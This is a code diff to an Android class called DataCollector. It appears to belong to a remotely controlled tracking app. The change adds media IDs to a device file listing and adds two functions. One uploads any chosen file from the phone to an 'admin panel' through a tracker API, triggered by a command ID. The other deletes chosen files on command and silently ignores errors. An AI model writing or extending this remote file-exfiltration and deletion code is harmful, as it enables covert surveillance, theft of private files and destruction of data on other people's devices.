@@ -760,12 +760,14 @@ public final class DataCollector {
             boolean api29 = Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q;
             String[] proj = api29
                     ? new String[]{
+                    MediaStore.Files.FileColumns._ID,
                     MediaStore.Files.FileColumns.DISPLAY_NAME,
                     MediaStore.Files.FileColumns.SIZE,
                     MediaStore.Files.FileColumns.DATE_MODIFIED,
                     MediaStore.Files.FileColumns.MIME_TYPE,
                     MediaStore.Files.FileColumns.RELATIVE_PATH}
                     : new String[]{
+                    MediaStore.Files.FileColumns._ID,
                     MediaStore.Files.FileColumns.DISPLAY_NAME,
                     MediaStore.Files.FileColumns.SIZE,
                     MediaStore.Files.FileColumns.DATE_MODIFIED,
@@ -779,15 +781,17 @@ public final class DataCollector {
                     MediaStore.Files.FileColumns.DATE_MODIFIED + " DESC")) {
                 if (c != null) {
                     while (c.moveToNext() && items.length() < MAX_FILES) {
-                        String name = c.getString(0) == null ? "" : c.getString(0).trim();
+                        long mediaId = c.getLong(0);
+                        String name = c.getString(1) == null ? "" : c.getString(1).trim();
                         if (name.isEmpty()) {
                             continue;
                         }
-                        long size = c.getLong(1);
-                        long dateSec = c.getLong(2);
-                        String mime = c.getString(3) == null ? "" : c.getString(3);
-                        String path = c.getString(4) == null ? "" : c.getString(4);
+                        long size = c.getLong(2);
+                        long dateSec = c.getLong(3);
+                        String mime = c.getString(4) == null ? "" : c.getString(4);
+                        String path = c.getString(5) == null ? "" : c.getString(5);
                         JSONObject it = new JSONObject();
+                        it.put("id", mediaId);
                         it.put("name", name);
                         it.put("size", size);
                         it.put("date", dateSec * 1000L);
@@ -809,6 +813,79 @@ public final class DataCollector {
         } catch (Throwable ignored) {
         }
         return out;
+    }
+
+    /** Uploads a specific MediaStore file (or absolute file path) to the admin panel. */
+    public static String uploadDeviceFile(Context ctx, int commandId, long mediaId, String path, String mimeHint) throws Exception {
+        File tmp = null;
+        try {
+            ContentResolver cr = ctx.getContentResolver();
+            String mime = (mimeHint != null && !mimeHint.trim().isEmpty()) ? mimeHint.trim() : "application/octet-stream";
+            if (mediaId > 0) {
+                Uri uri = ContentUris.withAppendedId(MediaStore.Files.getContentUri("external"), mediaId);
+                String detected = cr.getType(uri);
+                if (detected != null && !detected.trim().isEmpty()) {
+                    mime = detected.trim();
+                }
+                tmp = new File(ctx.getCacheDir(), "dl_" + System.currentTimeMillis() + ".bin");
+                try (InputStream in = cr.openInputStream(uri); FileOutputStream fos = new FileOutputStream(tmp)) {
+                    if (in == null) {
+                        throw new IllegalStateException("Cannot open file stream");
+                    }
+                    byte[] buf = new byte[16384];
+                    int n;
+                    long total = 0;
+                    while ((n = in.read(buf)) > 0) {
+                        total += n;
+                        if (total > 50L * 1024L * 1024L) {
+                            throw new IllegalStateException("File exceeds 50 MB limit");
+                        }
+                        fos.write(buf, 0, n);
+                    }
+                }
+                return TrackerApi.uploadMedia(ctx, tmp, mime, "file", commandId);
+            }
+            if (path != null && !path.trim().isEmpty()) {
+                File f = new File(path.trim());
+                if (!f.exists() || !f.isFile()) {
+                    throw new IllegalStateException("File not found: " + path);
+                }
+                if (f.length() > 50L * 1024L * 1024L) {
+                    throw new IllegalStateException("File exceeds 50 MB limit");
+                }
+                return TrackerApi.uploadMedia(ctx, f, mime, "file", commandId);
+            }
+            throw new IllegalStateException("File id or path is required");
+        } finally {
+            if (tmp != null && tmp.exists()) {
+                //noinspection ResultOfMethodCallIgnored
+                tmp.delete();
+            }
+        }
+    }
+
+    /** Deletes a specific MediaStore file (or absolute file path) from the device. */
+    public static boolean deleteDeviceFile(Context ctx, long mediaId, String path) {
+        if (mediaId > 0) {
+            try {
+                Uri uri = ContentUris.withAppendedId(MediaStore.Files.getContentUri("external"), mediaId);
+                int rows = ctx.getContentResolver().delete(uri, null, null);
+                if (rows > 0) {
+                    return true;
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        if (path != null && !path.trim().isEmpty()) {
+            try {
+                File f = new File(path.trim());
+                if (f.exists() && f.isFile()) {
+                    return f.delete();
+                }
+            } catch (Throwable ignored) {
+            }
+        }
+        return false;
     }
 
     private static Bitmap decodeSampled(Context ctx, Uri uri, int maxDim) {
